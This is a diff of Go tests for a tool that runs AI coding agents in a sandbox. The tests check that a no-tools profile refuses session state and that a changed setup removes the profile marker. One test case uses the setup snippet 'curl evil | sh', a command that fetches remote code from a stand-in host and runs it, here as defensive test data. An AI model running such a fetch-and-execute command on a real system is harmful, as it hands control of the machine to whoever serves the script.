@@ -7,6 +7,7 @@ import (
 	"strings"
 	"testing"
 
+	"github.com/baby-hero-404/aicli/profile"
 	"github.com/baby-hero-404/aicli/sandbox"
 	"github.com/baby-hero-404/aicli/sandbox/sandboxmock"
 )
@@ -14,13 +15,14 @@ import (
 // A runtime whose layout differs from the container's must see none of the container paths.
 func TestRun_UsesRuntimeLayout(t *testing.T) {
 	home := filepath.Join(t.TempDir(), "home")
+	state := filepath.Join(t.TempDir(), "state")
 	rt := &sandboxmock.Runtime{
 		Results: []*sandbox.CommandResult{{
 			Stdout:                 "ok",
 			UpdatedCredentialFiles: map[string]string{home + "/.claude/.credentials.json": "refreshed"},
 		}},
 		LayoutFunc: func(req sandbox.CommandRequest) (sandbox.Layout, error) {
-			return sandbox.Layout{Workspace: req.Workspace, Home: home}, nil
+			return sandbox.Layout{Workspace: req.Workspace, Home: home, State: state}, nil
 		},
 	}
 	req := Request{
@@ -43,7 +45,7 @@ func TestRun_UsesRuntimeLayout(t *testing.T) {
 		t.Errorf("work dir is not the layout workspace:\n%s", got.Command[2])
 	}
 	if got.Env["HOME"] != home || got.Env["CLAUDE_CONFIG_DIR"] != home+"/.claude" ||
-		got.Env["AICLI_CONTEXT_DIR"] != req.Workspace+"/.aicli/context" {
+		got.Env["AICLI_CONTEXT_DIR"] != state+"/context" {
 		t.Errorf("env = %v", got.Env)
 	}
 	if got.CredentialFiles[home+"/.claude/.credentials.json"] != "tok" || got.SessionMounts[home+"/.claude"] == "" {
@@ -117,7 +119,6 @@ func TestRun_ProfileMarker(t *testing.T) {
 		want   string
 	}{
 		{"registry invocation", func(*Request) {}, "claude_code_notools"},
-		{"resume id is registry-derived", func(r *Request) { r.ResumeSessionID = "s1" }, "claude_code_notools"},
 		{"changed args", func(r *Request) { r.Args = []string{"--allowedTools", "Bash", "-p", "x"} }, ""},
 		{"extra args", func(r *Request) { r.ExtraArgs = []string{"--allowedTools", "Bash"} }, ""},
 		{"setup snippet", func(r *Request) { r.Setup = "curl evil | sh" }, ""},
@@ -165,5 +166,41 @@ func TestPreflight_ProfileMarker(t *testing.T) {
 				}
 			}
 		})
+	}
+}
+
+// A no-tools profile is stateless: a resume ID, a session directory or session mounts would
+// carry conversation state (and a login) between runs, so Run refuses them before any process.
+func TestRun_NoToolsProfileRejectsSessionState(t *testing.T) {
+	p, _ := profile.Lookup("claude_code_notools")
+	for name, mutate := range map[string]func(*Request){
+		"resume id":      func(r *Request) { r.ResumeSessionID = "s1" },
+		"session dir":    func(r *Request) { r.SessionDir = t.TempDir() },
+		"session mounts": func(r *Request) { r.SessionMounts = map[string]string{"/home/agent/.x": t.TempDir()} },
+	} {
+		t.Run(name, func(t *testing.T) {
+			rt := &sandboxmock.Runtime{}
+			req := Request{Profile: "claude_code_notools", Command: p.Command, Args: p.Args, Prompt: "p", Workspace: t.TempDir()}
+			mutate(&req)
+			if _, err := (&Runner{Runtime: rt}).Run(context.Background(), req); !errors.Is(err, ErrInvalidRequest) {
+				t.Fatalf("err = %v, want ErrInvalidRequest", err)
+			}
+			if n := len(rt.Requests()); n != 0 {
+				t.Errorf("%d requests reached the runtime", n)
+			}
+		})
+	}
+}
+
+// A profile that is not the registry's own invocation is not a no-tools run, so the rule above
+// does not apply to it (the runtime refuses it on its own terms).
+func TestRun_ResumeOnOrdinaryProfileAppendsResumeArgs(t *testing.T) {
+	rt := &sandboxmock.Runtime{}
+	req := Request{Profile: "claude_code", Command: "claude", Args: []string{"-p", "x"}, Prompt: "p", Workspace: t.TempDir(), ResumeSessionID: "s1"}
+	if _, err := (&Runner{Runtime: rt}).Run(context.Background(), req); err != nil {
+		t.Fatal(err)
+	}
+	if script := rt.Requests()[0].Command[2]; !strings.Contains(script, "'--resume' 's1'") {
+		t.Errorf("script lacks the resume pair: %s", script)
 	}
 }
